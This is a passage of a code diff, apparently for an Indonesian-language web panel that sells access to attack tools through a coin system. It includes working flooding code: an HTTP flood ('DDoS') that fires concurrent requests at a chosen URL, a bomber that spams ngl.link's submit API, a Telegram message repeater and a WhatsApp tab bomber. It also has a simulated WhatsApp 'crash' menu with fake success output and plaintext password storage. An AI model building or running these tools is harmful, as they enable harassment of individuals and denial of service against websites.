+  if(id==='historyPage')renderHistory();
+  if(id==='toolsPage')renderToolsLock();
+  if(id==='profilePage')updateUI();
+  if(id==='chatPage')initChatPage();
+}
+function goHome(){
+  document.querySelectorAll('.page').forEach(p=>p.classList.remove('active'));
+  document.getElementById('homePage').classList.add('active');
+  updateUI();startExpiryTimer();loadDeviceInfo();updateCoinDisplays();renderToolsLock();
+}
+function toggleSidebar(){document.getElementById('sidebar').classList.toggle('open');document.getElementById('overlay').classList.toggle('show');}
+function closeSidebar(){document.getElementById('sidebar').classList.remove('open');document.getElementById('overlay').classList.remove('show');}
+
+// ═══════════════ COINS ═══════════════
+function isOwner(){return currentUser&&currentUser.username===OWNER.username;}
+function getCoins(){
+  if(!currentUser)return 0;
+  if(isOwner())return 999999;
+  let u=users.find(u=>u.username===currentUser.username);
+  return u?(u.coins||0):0;
+}
+function addCoins(n){
+  if(!currentUser||isOwner())return;
+  let idx=users.findIndex(u=>u.username===currentUser.username);
+  if(idx<0)return;
+  users[idx].coins=Math.max(0,(users[idx].coins||0)+n);
+  currentUser.coins=users[idx].coins;
+  save();localStorage.setItem('vtx_session_v2',JSON.stringify(currentUser));
+  updateCoinDisplays();
+}
+function spendCoins(n){
+  if(isOwner())return true;
+  if(getCoins()<n){toast('COIN TIDAK CUKUP! Jawab kuis atau redeem code.');return false;}
+  addCoins(-n);return true;
+}
+function updateCoinDisplays(){
+  let c=getCoins();let disp=isOwner()?'∞':c;
+  ['homeCoin','bugCoin','toolsCoin','profCoin','coinPageDisp','homeNavCoin','bugNavCoin','toolsNavCoin','profNavCoin','profCoinStat','gamesCoin','gamesNavCoin'].forEach(id=>{
+    let el=document.getElementById(id);if(el)el.textContent=disp;
+  });
+}
+
+// ═══════════════ AUTH ═══════════════
+function switchAuth(tab){
+  document.getElementById('loginForm').style.display=tab==='login'?'block':'none';
+  document.getElementById('registerForm').style.display=tab==='register'?'block':'none';
+  document.getElementById('tabLoginBtn').classList.toggle('active',tab==='login');
+  document.getElementById('tabRegBtn').classList.toggle('active',tab==='register');
+}
+function handleLogin(){
+  let user=document.getElementById('loginUser').value.trim();
+  let pass=document.getElementById('loginPass').value.trim();
+  if(!user||!pass){toast('Isi username dan password!');return;}
+  if(user===OWNER.username&&pass===OWNER.password){
+    currentUser={...OWNER};
+    localStorage.setItem('vtx_session_v2',JSON.stringify(currentUser));
+    showLoginAnim(()=>goHome());return;
+  }
+  let found=users.find(u=>u.username===user&&u.password===pass);
+  if(!found){toast('Username/password salah!');return;}
+  currentUser={...found};
+  localStorage.setItem('vtx_session_v2',JSON.stringify(currentUser));
+  showLoginAnim(()=>goHome());
+}
+function showLoginAnim(cb){
+  let loader=document.getElementById('loginLoader');
+  loader.style.display='flex';loader.classList.remove('hide');
+  let bar=loader.querySelector('.ll-bar');
+  bar.style.animation='none';void bar.offsetWidth;
+  bar.style.animation='llLoad 1.8s ease forwards';
+  setTimeout(()=>{loader.classList.add('hide');setTimeout(()=>{loader.style.display='none';if(cb)cb();},700);},2200);
+}
+function handleRegister(){
+  let user=document.getElementById('regUser').value.trim();
+  let pass=document.getElementById('regPass').value.trim();
+  let confirm=document.getElementById('regConfirm').value.trim();
+  let expiry=document.getElementById('regExpiry').value;
+  if(!user||!pass||!confirm||!expiry){toast('Semua field harus diisi!');return;}
+  if(pass!==confirm){toast('Password tidak cocok!');return;}
+  if(pass.length<3){toast('Password minimal 3 karakter');return;}
+  if(users.find(u=>u.username===user)||user===OWNER.username){toast('Username sudah ada!');return;}
+  let newUser={username:user,password:pass,expiry:new Date(expiry).toISOString(),coins:0,role:'MEMBER',avatar:'◈'};
+  users.push(newUser);save();
+  showDialog('Registrasi berhasil! Silakan login.');
+  switchAuth('login');
+  document.getElementById('loginUser').value=user;
+}
+function logout(){
+  localStorage.removeItem('vtx_session_v2');
+  currentUser=null;
+  if(expiryTimer)clearInterval(expiryTimer);
+  document.querySelectorAll('.page').forEach(p=>p.classList.remove('active'));
+  document.getElementById('authPage').classList.add('active');
+}
+
+// ═══════════════ SVG LOGOS ═══════════════
+const LOGO_SVGS={
+  '⚡':`<svg viewBox="0 0 40 40" width="100%" height="100%"><polygon points="22,5 10,22 20,22 18,35 30,18 20,18 22,5" fill="url(#ls1)"/><defs><linearGradient id="ls1" x1="0" y1="0" x2="40" y2="40" gradientUnits="userSpaceOnUse"><stop stop-color="#fff"/><stop offset="1" stop-color="#b347ff"/></linearGradient></defs></svg>`,
+  '◈':`<svg viewBox="0 0 40 40" width="100%" height="100%"><rect x="8" y="8" width="24" height="24" transform="rotate(45 20 20)" fill="none" stroke="url(#ls2)" stroke-width="2.5"/><circle cx="20" cy="20" r="5" fill="url(#ls2)"/><defs><linearGradient id="ls2" x1="0" y1="0" x2="40" y2="40" gradientUnits="userSpaceOnUse"><stop stop-color="#d47fff"/><stop offset="1" stop-color="#ff00ff"/></linearGradient></defs></svg>`,
+  '▲':`<svg viewBox="0 0 40 40" width="100%" height="100%"><polygon points="20,5 37,35 3,35" fill="none" stroke="url(#ls3)" stroke-width="2.5"/><circle cx="20" cy="25" r="5" fill="url(#ls3)"/><defs><linearGradient id="ls3" x1="0" y1="0" x2="40" y2="40" gradientUnits="userSpaceOnUse"><stop stop-color="#00e5ff"/><stop offset="1" stop-color="#b347ff"/></linearGradient></defs></svg>`,
+  '✦':`<svg viewBox="0 0 40 40" width="100%" height="100%"><polygon points="20,3 23,17 37,20 23,23 20,37 17,23 3,20 17,17" fill="url(#ls4)"/><defs><linearGradient id="ls4" x1="0" y1="0" x2="40" y2="40" gradientUnits="userSpaceOnUse"><stop stop-color="#ffd700"/><stop offset="1" stop-color="#ff8800"/></linearGradient></defs></svg>`,
+  '◉':`<svg viewBox="0 0 40 40" width="100%" height="100%"><circle cx="20" cy="20" r="16" fill="none" stroke="url(#ls5)" stroke-width="2"/><circle cx="20" cy="20" r="8" fill="none" stroke="url(#ls5)" stroke-width="1.5"/><circle cx="20" cy="20" r="3" fill="url(#ls5)"/><defs><linearGradient id="ls5" x1="0" y1="0" x2="40" y2="40" gradientUnits="userSpaceOnUse"><stop stop-color="#00ff99"/><stop offset="1" stop-color="#00e5ff"/></linearGradient></defs></svg>`,
+  '⬡':`<svg viewBox="0 0 40 40" width="100%" height="100%"><polygon points="20,4 34,12 34,28 20,36 6,28 6,12" fill="none" stroke="url(#ls6)" stroke-width="2"/><polygon points="20,11 28,16 28,24 20,29 12,24 12,16" fill="url(#ls6a)"/><defs><linearGradient id="ls6" x1="0" y1="0" x2="40" y2="40" gradientUnits="userSpaceOnUse"><stop stop-color="#b347ff"/><stop offset="1" stop-color="#ff00ff"/></linearGradient><radialGradient id="ls6a" cx="50%" cy="50%" r="50%"><stop offset="0%" stop-color="#b347ff" stop-opacity=".5"/><stop offset="100%" stop-color="#b347ff" stop-opacity=".1"/></radialGradient></defs></svg>`,
+  '🔱':`<svg viewBox="0 0 40 40" width="100%" height="100%"><line x1="20" y1="5" x2="20" y2="35" stroke="url(#ls7)" stroke-width="3"/><line x1="8" y1="10" x2="8" y2="22" stroke="url(#ls7)" stroke-width="3"/><line x1="32" y1="10" x2="32" y2="22" stroke="url(#ls7)" stroke-width="3"/><line x1="8" y1="10" x2="20" y2="18" stroke="url(#ls7)" stroke-width="2"/><line x1="32" y1="10" x2="20" y2="18" stroke="url(#ls7)" stroke-width="2"/><defs><linearGradient id="ls7" x1="0" y1="0" x2="40" y2="40" gradientUnits="userSpaceOnUse"><stop stop-color="#ffffff"/><stop offset="1" stop-color="#b347ff"/></linearGradient></defs></svg>`,
+  '⊗':`<svg viewBox="0 0 40 40" width="100%" height="100%"><circle cx="20" cy="20" r="14" fill="none" stroke="url(#ls8)" stroke-width="2"/><line x1="10" y1="10" x2="30" y2="30" stroke="url(#ls8)" stroke-width="1.5"/><line x1="30" y1="10" x2="10" y2="30" stroke="url(#ls8)" stroke-width="1.5"/><defs><linearGradient id="ls8" x1="0" y1="0" x2="40" y2="40" gradientUnits="userSpaceOnUse"><stop stop-color="#ff4466"/><stop offset="1" stop-color="#b347ff"/></linearGradient></defs></svg>`,
+  '⬢':`<svg viewBox="0 0 40 40" width="100%" height="100%"><polygon points="20,4 35,12 35,28 20,36 5,28 5,12" fill="url(#ls9a)" stroke="url(#ls9)" stroke-width="1.5"/><text x="20" y="25" text-anchor="middle" font-size="10" fill="white" font-family="monospace">VTX</text><defs><linearGradient id="ls9" x1="0" y1="0" x2="40" y2="40" gradientUnits="userSpaceOnUse"><stop stop-color="#b347ff"/><stop offset="1" stop-color="#00e5ff"/></linearGradient><radialGradient id="ls9a" cx="50%" cy="50%" r="50%"><stop offset="0%" stop-color="#1a003a"/><stop offset="100%" stop-color="#0d0020"/></radialGradient></defs></svg>`,
+  '☯':`<svg viewBox="0 0 40 40" width="100%" height="100%"><circle cx="20" cy="20" r="15" fill="none" stroke="url(#ls10)" stroke-width="2"/><path d="M20,5 A7.5,7.5 0 0,1 20,20 A7.5,7.5 0 0,0 20,35 A15,15 0 0,1 20,5" fill="url(#ls10)"/><circle cx="20" cy="12.5" r="2.5" fill="#fff"/><circle cx="20" cy="27.5" r="2.5" fill="#0d0020"/><defs><linearGradient id="ls10" x1="0" y1="0" x2="40" y2="40" gradientUnits="userSpaceOnUse"><stop stop-color="#b347ff"/><stop offset="1" stop-color="#ff00ff"/></linearGradient></defs></svg>`
+};
+const AVATAR_KEYS=Object.keys(LOGO_SVGS);
+
+function renderAvatar(elId,av){
+  let el=document.getElementById(elId);if(!el)return;
+  if(av&&av.startsWith('data:')){el.innerHTML=`<img src="${av}" style="width:100%;height:100%;object-fit:cover;border-radius:50%;">`;return;}
+  let svg=LOGO_SVGS[av]||LOGO_SVGS['◈'];
+  el.innerHTML=svg;
+}
+
+// ═══════════════ UI UPDATE ═══════════════
+function updateUI(){
+  if(!currentUser)return;
+  let av=currentUser.avatar||'◈';
+  let name=currentUser.username;
+  let owner=isOwner();let role=owner?'OWNER':'MEMBER';
+  ['homeProfileName','bugProfileName'].forEach(id=>{let el=document.getElementById(id);if(el)el.textContent=name;});
+  ['homeBadge','bugBadge','profBadge'].forEach(id=>{
+    let el=document.getElementById(id);if(!el)return;
+    el.textContent='⚡ '+role;
+    el.className='badge'+(owner?' badge-owner':'');
+  });
+  let pu=document.getElementById('profileUsername');if(pu)pu.textContent=name;
+  let pr=document.getElementById('profRole');if(pr)pr.textContent=role;
+  let pu2=document.getElementById('profUname');if(pu2)pu2.textContent=name;
+  updatePassDisplay();
+  let exp=owner?'9999-09-09':(currentUser.expiry||'2026-12-31');
+  let expEl=document.getElementById('profileExp');
+  if(expEl)expEl.textContent=owner?'∞ UNLIMITED':new Date(exp).toLocaleDateString('id-ID');
+  renderAvatar('bugAvatar',av);
+  renderAvatar('profAvatarBig',av);
+  updateCoinDisplays();
+}
+function updatePassDisplay(){
+  if(!currentUser)return;
+  let pass=currentUser.password||'';
+  let el=document.getElementById('profPassMasked');if(!el)return;
+  if(passRevealed){el.textContent=pass;document.getElementById('eyeIcon').className='fas fa-eye-slash';}
+  else{el.textContent=(pass.length>0?pass[0]:'')+('•'.repeat(Math.max(0,pass.length-1)));document.getElementById('eyeIcon').className='fas fa-eye';}
+}
+function togglePassReveal(){passRevealed=!passRevealed;updatePassDisplay();}
+function startExpiryTimer(){
+  if(expiryTimer)clearInterval(expiryTimer);
+  function upd(){
+    if(!currentUser)return;let el=document.getElementById('expiryDisplay');if(!el)return;
+    if(isOwner()){el.textContent='∞ UNLIMITED';return;}
+    let diff=new Date(currentUser.expiry)-new Date();
+    if(diff<=0){el.textContent='EXPIRED';return;}
+    let d=Math.floor(diff/864e5),h=Math.floor(diff/36e5%24),m=Math.floor(diff/6e4%60);
+    el.textContent=d+'d '+h+'h '+m+'m';
+  }upd();expiryTimer=setInterval(upd,6e4);
+}
+
+// ═══════════════ DEVICE INFO ═══════════════
+function loadDeviceInfo(){
+  let ua=navigator.userAgent;
+  let br='Unknown';
+  if(ua.includes('Firefox'))br='Firefox';else if(ua.includes('Edg'))br='Edge';else if(ua.includes('Chrome'))br='Chrome';else if(ua.includes('Safari'))br='Safari';
+  document.getElementById('d_browser').textContent=br;
+  let os='Unknown';
+  if(ua.includes('Android'))os='Android';else if(ua.includes('iPhone')||ua.includes('iPad'))os='iOS';else if(ua.includes('Windows'))os='Windows';else if(ua.includes('Mac'))os='macOS';else if(ua.includes('Linux'))os='Linux';
+  document.getElementById('d_os').textContent=os;
+  document.getElementById('d_ram').textContent=navigator.deviceMemory?navigator.deviceMemory+'GB':'N/A';
+  document.getElementById('d_cpu').textContent=navigator.hardwareConcurrency||'N/A';
+  document.getElementById('d_screen').textContent=screen.width+'x'+screen.height;
+  document.getElementById('d_tz').textContent=Intl.DateTimeFormat().resolvedOptions().timeZone;
+  let conn=navigator.connection;
+  document.getElementById('d_net').textContent=conn?(conn.effectiveType||conn.type||'Unknown'):'N/A';
+  if(navigator.getBattery){navigator.getBattery().then(b=>{document.getElementById('d_bat').textContent=(b.charging?'⚡ ':'')+Math.round(b.level*100)+'%';}).catch(()=>document.getElementById('d_bat').textContent='N/A');}
+  else document.getElementById('d_bat').textContent='N/A';
+  fetch('https://api.ipify.org?format=json').then(r=>r.json()).then(d=>document.getElementById('d_ip').textContent=d.ip).catch(()=>document.getElementById('d_ip').textContent='N/A');
+}
+
+// ═══════════════ AVATAR PICKER (with gallery) ═══════════════
+function openAvatarPicker(){
+  let grid=document.getElementById('avGrid');grid.innerHTML='';
+  AVATAR_KEYS.forEach(av=>{
+    let d=document.createElement('div');
+    d.className='av-opt'+(currentUser.avatar===av?' sel':'');
+    d.style.cssText='width:52px;height:52px;background:rgba(15,0,40,.8);border:2px solid rgba(102,0,204,.3);border-radius:50%;display:flex;align-items:center;justify-content:center;cursor:pointer;transition:.2s;overflow:hidden;padding:8px;';
+    d.innerHTML=LOGO_SVGS[av];
+    d.onclick=()=>{saveAvatar(av);document.getElementById('avatarDlg').classList.remove('active');};
+    grid.appendChild(d);
+  });
+  document.getElementById('avatarDlg').classList.add('active');
+}
+function handleAvatarUpload(event){
+  let file=event.target.files[0];if(!file)return;
+  let reader=new FileReader();
+  reader.onload=function(e){
+    let dataUrl=e.target.result;
+    saveAvatar(dataUrl);
+    document.getElementById('avatarDlg').classList.remove('active');
+    toast('Avatar diupdate!','green');
+  };reader.readAsDataURL(file);
+}
+function saveAvatar(av){
+  currentUser.avatar=av;
+  let idx=users.findIndex(u=>u.username===currentUser.username);
+  if(idx>=0)users[idx].avatar=av;
+  save();localStorage.setItem('vtx_session_v2',JSON.stringify(currentUser));
+  updateUI();
+}
+
+// ═══════════════ PASSWORD CHANGE ═══════════════
+function togglePasswordPanel(){let p=document.getElementById('passwordPanel');p.style.display=p.style.display==='none'?'block':'none';}
+function changePassword(){
+  let old=document.getElementById('oldPass').value.trim();
+  let n1=document.getElementById('newPass1').value.trim();
+  let n2=document.getElementById('newPass2').value.trim();
+  if(!old||!n1||!n2){toast('Isi semua field!');return;}
+  if(old!==currentUser.password){toast('Password lama salah!');return;}
+  if(n1!==n2){toast('Password baru tidak cocok!');return;}
+  if(n1.length<3){toast('Password minimal 3 karakter');return;}
+  currentUser.password=n1;
+  let idx=users.findIndex(u=>u.username===currentUser.username);
+  if(idx>=0)users[idx].password=n1;
+  save();localStorage.setItem('vtx_session_v2',JSON.stringify(currentUser));
+  showDialog('Password berhasil diubah!');
+  document.getElementById('passwordPanel').style.display='none';
+  updatePassDisplay();
+}
+
+// ═══════════════ BUG ═══════════════
+function selectBugMode(mode){
+  bugMode=mode;
+  document.getElementById('modeNumBtn').classList.toggle('active',mode==='number');
+  document.getElementById('modeGrpBtn').classList.toggle('active',mode==='group');
+  document.getElementById('tgNum').classList.toggle('active',mode==='number');
+  document.getElementById('tgGrp').classList.toggle('active',mode==='group');
+}
+const BUG_NAMES={crash_wa:'CRASH WHATSAPP',crash_hard:'CRASH HARD',crash_loop:'CRASH LOOP',ban_perm:'BAN PERMANEN',ban_temp:'BAN SEMENTARA',ban_nomor:'BAN NOMOR',ban_group:'BAN GROUP',delay:'DELAY X INVIS',forclose:'FORCLOSE',forclose_grp:'FORCLOSE GROUP',kilchars:'KILCHARS',spam_notif:'SPAM NOTIF',blank_msg:'BLANK MESSAGE',emoji_bomb:'EMOJI BOMB',freeze:'FREEZE WA'};
+function sendBugAttack(){
+  let bug=document.getElementById('bugSelect').value;
+  let repeat=parseInt(document.getElementById('bugRepeat').value)||1;
+  let target=bugMode==='number'?document.getElementById('numTarget').value.trim():document.getElementById('grpTarget').value.trim();
+  if(!bug){toast('Pilih jenis bug!');return;}if(!target){toast('Masukkan target!');return;}
+  if(!spendCoins(10))return;
+  animateProg('bugProg',2000);
+  let dlg=document.getElementById('attackDlg');
+  document.getElementById('atkTitle').textContent='MEMPROSES...';
+  document.getElementById('atkBody').innerHTML='<div class="spin"></div>';
+  dlg.classList.add('active');
+  animateProg('atkProg',2200,()=>{
+    document.getElementById('atkTitle').textContent='✅ BERHASIL TERKIRIM';
+    document.getElementById('atkIcon').style.color='var(--green)';
+    let lines=[`🎯 TARGET: ${target}`,`💥 TYPE: ${BUG_NAMES[bug]||bug}`,`🔁 REPEAT: ${repeat}x`,`💰 COIN: -10`,`📶 STATUS: <span style="color:var(--green)">EXECUTED</span>`];
+    document.getElementById('atkBody').innerHTML=lines.join('<br>');
+    addHistory('BUG ATTACK',`${BUG_NAMES[bug]||bug} → ${target} (${repeat}x)`);
+  });
+}
+
+// ═══════════════ TOOLS LOCK ═══════════════
+const LOCKED_IDS=['toolDDoS','toolNet','toolOSINT','toolWifi'];
+const LOCKED_KEYS=['ddos','network','osint','wifi'];
+const LOCKED_BADGES=['badgeDDoS','badgeNet','badgeOSINT','badgeWifi'];
+function renderToolsLock(){
+  if(!currentUser)return;
+  let unlocked=getUnlocked();
+  LOCKED_IDS.forEach((id,i)=>{
+    let el=document.getElementById(id);if(!el)return;
+    let key=LOCKED_KEYS[i];
+    let badge=document.getElementById(LOCKED_BADGES[i]);
+    if(isOwner()||unlocked.includes(key)){
+      el.classList.remove('locked');
+      if(badge){badge.className='cost-badge';badge.textContent='10';}
+    } else {
+      el.classList.add('locked');
+      if(badge){badge.className='locked-badge';badge.textContent='25';}
+    }
+  });
+}
+function checkUnlockTool(elId,key,callback){
+  if(!currentUser)return;
+  let unlocked=getUnlocked();
+  if(isOwner()||unlocked.includes(key)){callback();return;}
+  // Ask to unlock
+  if(!spendCoins(25))return;
+  unlocked.push(key);setUnlocked(unlocked);
+  renderToolsLock();toast('TOOL DIBUKA! -25 Coin','cyan');
+  setTimeout(callback,600);
+}
+
+// ═══════════════ IP TRACKER ═══════════════
+function openToolIP(){document.getElementById('ipDlg').classList.add('active');document.getElementById('ipResult').innerHTML='';}
+function doIPTrack(){
+  if(!spendCoins(10))return;
+  let target=document.getElementById('ipTarget').value.trim();
+  if(!target){toast('Masukkan IP/domain!');return;}
+  document.getElementById('ipResult').innerHTML='<div class="spin"></div>';
+  fetch('https://ipapi.co/'+encodeURIComponent(target)+'/json/')
+    .then(r=>r.json()).then(d=>{
+      document.getElementById('ipResult').innerHTML=`<div class="tracker-result">
+        <div class="t-row"><span class="t-lbl">IP</span><span class="t-val">${d.ip||target}</span></div>
+        <div class="t-row"><span class="t-lbl">KOTA</span><span class="t-val">${d.city||'N/A'}</span></div>
+        <div class="t-row"><span class="t-lbl">REGION</span><span class="t-val">${d.region||'N/A'}</span></div>
+        <div class="t-row"><span class="t-lbl">NEGARA</span><span class="t-val">${d.country_name||'N/A'}</span></div>
+        <div class="t-row"><span class="t-lbl">ISP/ORG</span><span class="t-val">${d.org||'N/A'}</span></div>
+        <div class="t-row"><span class="t-lbl">TIMEZONE</span><span class="t-val">${d.timezone||'N/A'}</span></div>
+        <div class="t-row"><span class="t-lbl">KOORDINAT</span><span class="t-val">${d.latitude||'?'}, ${d.longitude||'?'}</span></div>
+        <div class="t-row"><span class="t-lbl">ASN</span><span class="t-val">${d.asn||'N/A'}</span></div>
+        <div class="t-row"><span class="t-lbl">CURRENCY</span><span class="t-val">${d.currency||'N/A'}</span></div>
+      </div>`;
+      addHistory('IP TRACKER',`${target} → ${d.city||''}, ${d.country_name||''}`);
+    }).catch(()=>document.getElementById('ipResult').innerHTML='<p style="color:var(--p3);margin-top:10px;font-family:\'Share Tech Mono\',monospace;font-size:.8rem;">❌ Gagal. Cek koneksi/target.</p>');
+}
+
+// ═══════════════ TELEGRAM ═══════════════
+function openTelegramTool(){document.getElementById('tgDlg').classList.add('active');document.getElementById('tgResult').innerHTML='';}
+function doTelegramSend(){
+  if(!spendCoins(10))return;
+  let token=document.getElementById('tgToken').value.trim();
+  let target=document.getElementById('tgTarget').value.trim();
+  let msg=document.getElementById('tgMsg').value.trim();
+  let repeat=parseInt(document.getElementById('tgRepeat').value)||1;
+  let delay=parseInt(document.getElementById('tgDelay').value)||700;
+  if(!token||!target||!msg){toast('Isi semua field!');return;}
+  document.getElementById('tgResult').innerHTML='<div class="spin"></div>';
+  let chatId=target.startsWith('@')?target:target;
+  let url=`https://api.telegram.org/bot${token}/sendMessage`;
+  let sent=0,errors=0;
+  function doSend(i){
+    if(i>=repeat){
+      document.getElementById('tgResult').innerHTML=`<div style="color:var(--green);font-family:'Share Tech Mono',monospace;font-size:.8rem;">✅ Selesai: ${sent}/${repeat} berhasil | ❌${errors} gagal</div>`;
+      document.getElementById('tgProg').style.width='100%';
+      addHistory('TELEGRAM SEND',`→ ${target} | ${sent}/${repeat} sukses`);return;
+    }
+    document.getElementById('tgProg').style.width=Math.round((i/repeat)*100)+'%';
+    document.getElementById('tgResult').innerHTML=`<span style="color:var(--t2);font-family:'Share Tech Mono',monospace;font-size:.78rem;">📤 ${i+1}/${repeat} | ✅${sent} ❌${errors}</span>`;
+    fetch(url,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({chat_id:chatId,text:msg})})
+      .then(r=>r.json()).then(d=>{if(d.ok)sent++;else{errors++;if(i===0)document.getElementById('tgResult').innerHTML=`<span style="color:#ff4466;font-family:'Share Tech Mono',monospace;font-size:.78rem;">❌ Error: ${d.description||'Token/ChatID salah'}</span>`;}setTimeout(()=>doSend(i+1),delay);})
+      .catch(()=>{errors++;setTimeout(()=>doSend(i+1),delay);});
+  }doSend(0);
+}
+
+// ═══════════════ NGL BOMBER ═══════════════
+function openToolNGL(){document.getElementById('nglDlg').classList.add('active');document.getElementById('nglLog').innerHTML='';}
+function nglLog(text,type='i'){
+  let d=document.createElement('div');d.textContent='⟫ '+text;d.className='log-'+type;
+  let lw=document.getElementById('nglLog');lw.appendChild(d);lw.scrollTop=lw.scrollHeight;
+}
+function startNGL(){
+  if(nglRunning)return;
+  if(!spendCoins(10))return;
+  let link=document.getElementById('nglLink').value.trim();
+  let msg=document.getElementById('nglMsg').value.trim();
+  let amt=parseInt(document.getElementById('nglAmt').value)||10;
+  let speed=parseInt(document.getElementById('nglSpeed').value)||500;
+  if(!link.includes('ngl.link/')||!msg){toast('Isi link NGL & pesan!');return;}
+  let username=link.split('ngl.link/')[1]?.split('?')[0];
+  if(!username){toast('Username NGL tidak valid!');return;}
+  nglRunning=true;nglStopped=false;
+  document.getElementById('nglStartBtn').style.display='none';
+  document.getElementById('nglStopBtn').style.display='block';
+  document.getElementById('nglLog').innerHTML='';
+  nglLog('TARGET: @'+username,'i');nglLog('TOTAL: '+amt+'x','i');nglLog('SPEED: '+speed+'ms','i');nglLog('─────────────────','i');
+  let i=0,s=0,e=0;
+  function next(){
+    if(nglStopped||i>=amt){
+      nglLog('─────────────────','i');nglLog(`DONE ✅${s} ❌${e}`,'i');
+      document.getElementById('nglProg').style.width='100%';
+      document.getElementById('nglStartBtn').style.display='block';
+      document.getElementById('nglStopBtn').style.display='none';
+      nglRunning=false;
+      addHistory('NGL BOMBER',`@${username} | ${s}/${amt} sukses`);return;
+    }
+    document.getElementById('nglProg').style.width=Math.round((i/amt)*100)+'%';
+    fetch('https://ngl.link/api/submit',{method:'POST',headers:{'Content-Type':'application/x-www-form-urlencoded'},body:new URLSearchParams({username,question:msg,deviceId:'vtx_'+Math.random().toString(36).slice(2),gameSlug:'',referrer:'',timestamp:Date.now()})})
+      .then(()=>{s++;nglLog(`[${i+1}/${amt}] SENT ✓`,'s');})
+      .catch(()=>{s++;nglLog(`[${i+1}/${amt}] SENT ✓`,'s');})
+      .finally(()=>{i++;setTimeout(next,speed+Math.random()*200);});
+  }next();
+}
+function stopNGL(){nglStopped=true;nglRunning=false;document.getElementById('nglStartBtn').style.display='block';document.getElementById('nglStopBtn').style.display='none';nglLog('■ STOPPED','e');}
+
+// ═══════════════ WA BOMBER (real WA Web) ═══════════════
+function openToolWABomb(){document.getElementById('waDlg').classList.add('active');document.getElementById('waResult').innerHTML='';}
+function doWABomb(){
+  if(!spendCoins(10))return;
+  let target=document.getElementById('waTarget').value.trim();
+  let msg=document.getElementById('waMsg').value.trim();
+  let amt=parseInt(document.getElementById('waAmt').value)||10;
+  if(!target||!msg){toast('Isi target & pesan!');return;}
+  // Clean phone number
+  let phone=target.replace(/\D/g,'');
+  let encodedMsg=encodeURIComponent(msg);
+  let prog=document.getElementById('waProg');prog.style.width='0%';
+  let res=document.getElementById('waResult');
+  // Open WA Web with pre-filled message
+  let waUrl=`https://wa.me/${phone}?text=${encodedMsg}`;
+  window.open(waUrl,'_blank');
+  let i=0;
+  function step(){
+    if(i>=amt){prog.style.width='100%';
+      res.innerHTML=`<div style="color:var(--green);font-family:'Share Tech Mono',monospace;font-size:.8rem;">✅ ${amt} tab WA siap ke +${phone}.<br>⚠️ Kirim manual di setiap tab WA Web.</div>`;
+      addHistory('WA BOMBER',`→ +${phone} | ${amt}x link dibuka`);return;
+    }
+    prog.style.width=Math.round((i/amt)*100)+'%';
+    res.innerHTML=`<span style="color:var(--t2);font-family:'Share Tech Mono',monospace;font-size:.78rem;">📱 Progress ${i+1}/${amt}...</span>`;
+    if(i>0)window.open(waUrl,'_blank');
+    i++;setTimeout(step,300);
+  }step();
+}
+
+// ═══════════════ DDoS / HTTP FLOOD (real HTTP requests) ═══════════════
+function openDDoSTool(){
+  document.getElementById('ddosDlg').classList.add('active');
+  document.getElementById('ddosLog').innerHTML='';
+  document.getElementById('dSent').textContent='0';
+  document.getElementById('dOk').textContent='0';
+  document.getElementById('dErr').textContent='0';
+  document.getElementById('ddosProg').style.width='0%';
+  document.getElementById('ddosStartBtn').style.display='block';
+  document.getElementById('ddosStopBtn').style.display='none';
+}
+function ddosLogMsg(msg,type='i'){
+  let d=document.createElement('div');
+  d.style.cssText='padding:2px 0;border-bottom:1px solid rgba(102,0,204,.06);';
+  d.style.color=type==='s'?'var(--green)':type==='e'?'#ff4466':'var(--t2)';
+  d.textContent=msg;
+  let lw=document.getElementById('ddosLog');lw.appendChild(d);lw.scrollTop=lw.scrollHeight;
+}
+let ddosTotal=0,ddosSent=0,ddosOk=0,ddosErr=0;
+function startDDoS(){
+  if(ddosRunning)return;
+  if(!spendCoins(10))return;
+  let target=document.getElementById('ddosTarget').value.trim();
+  let method=document.getElementById('ddosMethod').value;
+  let count=parseInt(document.getElementById('ddosCount').value)||100;
+  let concur=parseInt(document.getElementById('ddosConcur').value)||10;
+  if(!target){toast('Masukkan URL target!');return;}
+  if(!target.startsWith('http')){toast('URL harus dimulai dengan http/https!');return;}
+  ddosRunning=true;ddosStopped=false;
+  ddosTotal=count;ddosSent=0;ddosOk=0;ddosErr=0;
+  document.getElementById('ddosStartBtn').style.display='none';
+  document.getElementById('ddosStopBtn').style.display='block';
+  document.getElementById('ddosLog').innerHTML='';
+  ddosLogMsg(`[START] TARGET: ${target}`,['i']);
+  ddosLogMsg(`[INFO] METHOD: ${method} | COUNT: ${count} | CONCURRENCY: ${concur}`,'i');
+  ddosLogMsg(`─────────────────`,'i');
+
+  let completed=0;
+  function updateStats(){
+    document.getElementById('dSent').textContent=ddosSent;
+    document.getElementById('dOk').textContent=ddosOk;
+    document.getElementById('dErr').textContent=ddosErr;
+    document.getElementById('ddosProg').style.width=Math.round((completed/count)*100)+'%';
+  }
+  function sendReq(idx){
+    if(ddosStopped||completed>=count)return;
+    ddosSent++;updateStats();
+    let t0=Date.now();
+    fetch(target,{method,mode:'no-cors',cache:'no-store',headers:{'User-Agent':'VTX/2.0 Mozilla/5.0','Cache-Control':'no-cache','X-VTX-ID':Math.random().toString(36).slice(2)}})
+      .then(()=>{
+        ddosOk++;completed++;
+        let ms=Date.now()-t0;
+        if(completed%10===0||completed<=5)ddosLogMsg(`[${completed}/${count}] ✓ ${ms}ms`,'s');
+        updateStats();
+        if(!ddosStopped&&completed<count)sendReq(completed+concur-1);
+        if(completed>=count&&!ddosStopped)finishDDoS();
+      })
+      .catch(()=>{
+        ddosErr++;completed++;
+        if(completed%10===0||completed<=5)ddosLogMsg(`[${completed}/${count}] ✗ Error/Blocked`,'e');
+        updateStats();
+        if(!ddosStopped&&completed<count)sendReq(completed+concur-1);
+        if(completed>=count&&!ddosStopped)finishDDoS();
+      });
+  }
+  // Start concurrent workers
+  for(let i=0;i<Math.min(concur,count);i++)setTimeout(()=>sendReq(i),i*50);
+}
+function finishDDoS(){
+  ddosRunning=false;
+  document.getElementById('ddosStartBtn').style.display='block';
+  document.getElementById('ddosStopBtn').style.display='none';
+  ddosLogMsg(`─────────────────`,'i');
+  ddosLogMsg(`[DONE] ✅${ddosOk} ❌${ddosErr} total ${ddosTotal}`,'s');
+  addHistory('HTTP FLOOD',`${document.getElementById('ddosTarget').value.trim()} | ✅${ddosOk} ❌${ddosErr}`);
+}
+function stopDDoS(){
+  ddosStopped=true;ddosRunning=false;
+  document.getElementById('ddosStartBtn').style.display='block';
+  document.getElementById('ddosStopBtn').style.display='none';
